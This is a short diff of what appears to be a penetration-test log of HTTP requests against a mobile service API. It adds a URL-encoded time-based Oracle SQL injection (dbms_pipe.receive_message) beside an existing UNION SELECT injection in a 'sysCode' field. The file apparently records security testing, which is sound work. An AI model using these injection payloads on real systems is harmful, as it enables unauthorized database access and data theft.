@@ -13,6 +13,8 @@ Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
 data={"sysCode":"('X') and 1=0 UNION SELECT USER,1,1 FROM dual WHERE 1=? OR 1=1 -- "}&isSecurity=0
+isSecurity=false&data=%7b%22sysCode%22%3a%221%20and%201%3ddbms_pipe.receive_message(('a')%2c5)%22%7d
+
 
 ### INJ-12 — supportSystem (true/false, lành tính)
 POST /ServiceMobile_V02/resources/commentAction/supportSystem HTTP/1.1
